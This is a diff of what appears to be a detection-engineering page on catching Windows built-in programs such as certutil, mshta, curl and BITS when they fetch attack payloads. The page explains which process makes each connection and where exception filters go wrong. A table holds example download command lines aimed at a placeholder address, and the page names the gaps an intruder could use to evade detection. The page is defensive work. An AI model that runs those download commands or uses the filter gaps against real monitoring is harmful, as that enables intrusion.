@@ -5,6 +5,9 @@ description: Catch curl, mshta, certutil and BITS fetching payloads on Windows, 
 badges: ["Sysmon 3", "16403", "T1105", "filters"]
 attack: ["T1105", "T1197", "T1218.005"]
 ---
+A download can look routine if the program making the connection came with the operating system. A rule looking for a new executable may have little to tell you about the transfer.
+
+To investigate the download, follow the request from the command line to the program that contacted the remote host. On Windows in particular, those two pieces of evidence can belong to different processes.
 
 > [!TIP] Page summary
 > - Alert when `certutil.exe`, `mshta.exe`, `curl.exe`, `regsvr32.exe` or `rundll32.exe` opens a connection to an address outside your own ranges (Sysmon event 3).
@@ -20,7 +23,7 @@ attack: ["T1105", "T1197", "T1218.005"]
 
 ### Downloads without a browser
 
-A download can escape your alerts for new executables if the operator uses a program that already ships with Windows. To find the second-stage download in network events, first work out which process made the connection.
+On Windows, an intruder can use a built-in program to fetch the next stage of an attack. You'll often see these programs called living-off-the-land binaries, or LOLBins. The distinction to look for below is whether the program downloads the file itself or asks a service to do it.
 
 Both `certutil` and `curl` connect directly, while `mshta` fetches and runs an HTA in one go. With `bitsadmin` or PowerShell's `Start-BitsTransfer`, you'll see a different process. Those commands queue a job that the BITS service runs from `svchost.exe`.
 
@@ -32,7 +35,7 @@ Both `certutil` and `curl` connect directly, while `mshta` fetches and runs an H
 | `bitsadmin /transfer j http://203.0.113.9/a.exe C:\Users\Public\a.exe` | `svchost.exe` (BITS) | BITS-Client event 16403 with `RemoteName` |
 | `Start-BitsTransfer -Source http://203.0.113.9/a.exe` | `svchost.exe` (BITS) | BITS-Client event 16403 |
 
-The operator writes the command line. Every rule you write on it is a rule they can study and step around. However they write it, the download still opens a connection from the LOLBin or the BITS service.
+The wording of a command can vary considerably between downloads. If you can identify the process that opened the connection, you have another way to recognise the transfer even when the command looks unfamiliar.
 
 ### Common rule failures
 
@@ -124,7 +127,9 @@ filter:
   condition: not selection
 ```
 
-The filter only works where your pipeline enriches connections with the parent from event 1, because Sysmon's network events do not carry `ParentImage`. Defender for Endpoint adds `InitiatingProcessParentFileName` in `DeviceNetworkEvents`, but that column holds the file name without its path, so any parent called `agent.exe` passes there. Without a parent field, exclude by the destination address instead and accept that an operator who finds the status page can reuse it.
+Before using the monitoring exception, check how the parent reached the network event. Sysmon doesn't include `ParentImage` on connections, so the filter needs your pipeline to add the parent from event 1.
+
+Defender for Endpoint includes `InitiatingProcessParentFileName` in `DeviceNetworkEvents`, but the field holds only a name. If you match on that name alone, any parent called `agent.exe` would qualify. If you have no parent field, you can exclude the destination address instead, at the cost of losing sight of someone else using that status page.
 
 ### Red team variations
 
